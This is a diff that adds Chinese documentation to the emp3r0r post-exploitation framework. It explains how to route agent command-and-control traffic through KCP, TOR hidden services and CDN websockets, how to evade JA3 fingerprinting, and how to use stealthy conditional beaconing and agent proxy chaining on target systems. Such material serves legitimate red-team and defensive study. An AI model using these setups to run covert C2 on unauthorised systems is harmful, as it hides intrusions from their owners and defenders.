@@ -152,3 +152,181 @@ run
 **对抗 JA3 指纹识别**：流量经过混淆，以避免被 SSL/TLS 客户端指纹识别技术（如 JA3）检测到。
 
 ### KCP
+
+**KCP**：一种具有加密功能的快速 UDP 隧道。
+
+#### 启用 KCP
+
+```bash
+generate --cc 1.2.3.4 --kcp
+```
+
+### TOR (洋葱路由)
+
+#### 设置 TOR 隐藏服务
+
+要在 emp3r0r 中使用 TOR，请在您的服务器上设置一个隐藏服务。
+
+TOR 配置示例 (`/etc/tor/torrc`)：
+
+```conf
+HiddenServiceDir /var/lib/tor/hidden_service/
+HiddenServicePort 443 127.0.0.1:8000
+```
+
+这里，`8000` 是 C2 端口，`443` 是隐藏服务端口。**注意**：请保持端口为 `443`，因为 emp3r0r 为 TOR 硬编码了该端口。
+
+配置完成后，获取您的洋葱域名：
+
+```bash
+sudo cat /var/lib/tor/hidden_service/hostname
+```
+
+这将为您提供 `.onion` 地址，例如：`cc.onion`。
+
+#### 为 TOR 生成 Agent
+
+生成 agent 时，使用 TOR `.onion` 地址作为 C2 服务器地址：
+
+```bash
+generate --cc cc.onion --proxy "socks5://127.0.0.1:9050"
+```
+
+这确保了 agent 通过 TOR 进行连接。在启动 agent 之前，请确保目标系统上正在运行 TOR 代理 (`socks5://127.0.0.1:9050`)。
+
+#### 运行带有 TOR 的 Agent
+
+默认情况下，agent 使用位于 `127.0.0.1:9050` 的本地 TOR 代理。运行 TOR 代理，然后启动 agent：
+
+```bash
+./agent
+```
+
+### 基于 Websocket 的 CDN
+
+#### 设置 CDN
+
+要使用 CDN，首先配置 CDN 提供商（例如 Cloudflare）将 websocket 流量转发到您的 C2 服务器。
+
+典型的架构如下：
+
+```text
+agent -> socks5 -> CDN -> Nginx -> emp3r0r websocket server -> CC
+```
+
+Nginx 应该将 websocket 流量代理到 emp3r0r C2 服务器。Nginx 配置示例：
+
+```conf
+location /emp3r0r {
+    proxy_pass http://127.0.0.1:9000/ws;
+    proxy_redirect off;
+    proxy_http_version 1.1;
+    proxy_set_header Upgrade $http_upgrade;
+    proxy_set_header Connection "upgrade";
+    proxy_set_header Host $http_host;
+
+    # 显示真实 IP
+    proxy_set_header X-Real-IP $remote_addr;
+    proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
+}
+```
+
+#### 为 CDN 生成 Agent
+
+生成 agent 时，使用您的域名作为 C2 服务器地址。例如，如果您使用的是 Cloudflare：
+
+```bash
+generate --cc wss://yourcdn.com/emp3r0r
+```
+
+#### 运行带有 CDN 支持的 C2 服务器
+
+在您的 C2 服务器上，使用以下命令启用 CDN 支持：
+
+```bash
+emp3r0r -cdn2proxy 9000
+```
+
+这里，`9000` 是 websocket 服务器的监听端口。
+
+### 上游代理 (Upstream Proxy)
+
+#### 代理支持
+
+emp3r0r agent 可以通过上游代理（包括 HTTP 或 SOCKS 代理）连接到 C2 服务器。在生成 agent 时设置代理地址。
+
+---
+
+## Agent 选项与特性
+
+### 条件 C2 (Conditional C2) 和混合模式 (Hybrid Mode)
+
+**什么是条件 C2**：
+条件 C2（混合模式）将 agent 的通信行为从持久连接（流模式 Stream Mode）转变为专门的信标模式（Beaconing Pattern）。Agent 不会保持与 C2 服务器的持续连接，而是定期检查一个“预检 (Preflight)”URL（例如 CDN 上的特定资源或沦陷的站点），以查看是否应该“唤醒”。
+
+**为什么要使用它**：
+1.  **隐蔽性**：极大地减少网络噪音。空闲的 agent 仅发出不频繁、看似无害的 HTTP 请求（预检检查）。
+2.  **安全性**：即使 C2 服务器离线或被屏蔽，agent 仍保持休眠和安全状态，仅在满足条件时尝试连接。
+3.  **混合效率**：当操作员在线并需要工作时，agent 切换到**流模式**（HTTP2 持久连接）以实现实时响应。当操作员断开连接时，agent 自动切换回隐蔽的信标模式。
+
+**工作原理**：
+1.  **信标 (Beaconing)**：agent 以随机间隔（由 `PreflightIntervalMin` 和 `PreflightIntervalMax` 定义）向配置的 `PreflightURL` 发送 `PreflightRequest`。
+2.  **验证**：
+    *   **独立模式**：如果使用 `emp3r0r-preflight` 工具，它总是返回“允许”。
+    *   **集成模式**：C2 服务器检查**当前是否有任何操作员连接**。如果有，则返回成功。
+3.  **激活**：成功后，agent 建立完整的 C2 隧道。失败/超时（无操作员）则重新进入休眠。
+
+- **配置**：在 `emp3r0r.json` 中设置 `PreflightURL`、`PreflightIntervalMin` 和 `PreflightIntervalMax`。
+- **独立模式**：使用 `emp3r0r-preflight` 托管一个总是允许连接的条件 C2 服务器（用于测试）。
+- **集成模式**：C2 服务器原生处理这些请求。
+
+### 自动代理 (Auto Proxy)
+
+Agent 可以使用 UDP 广播进行通信并形成代理链。这允许没有直接互联网访问的 agent 通过其他已连接的 agent 路由流量。
+
+### 基于 HTTPS 的 DNS (DoH)
+
+Agent 可以使用基于 HTTPS 的 DNS 来安全地解析 C2 连接的域名。
+
+
+
+## 高级特性
+
+### 将 Agent 带往 C2 (Bring Agents to C2)
+
+此特性允许一个已连接的 agent 通过充当中介来代理另一个无法直接连接到 C2 的 agent。
+
+#### 示例命令
+
+```bash
+use bring2cc
+set target 192.168.1.10
+```
+
+---
+
+## 运行 Agent
+
+### 直接连接（对抗 JA3 指纹识别）
+
+在目标系统上直接运行 agent 二进制文件：
+
+```bash
+./agent
+```
+
+### TOR 连接
+
+在目标系统上启动 TOR 代理，然后运行 agent：
+
+```bash
+./agent
+```
+
+### CDN 连接
+
+使用您的域名作为 C2 服务器，并在生成 agent 时指定 CDN 代理：
+
+```bash
+generate --cc wss://yourcdn.com/emp3r0r
+```
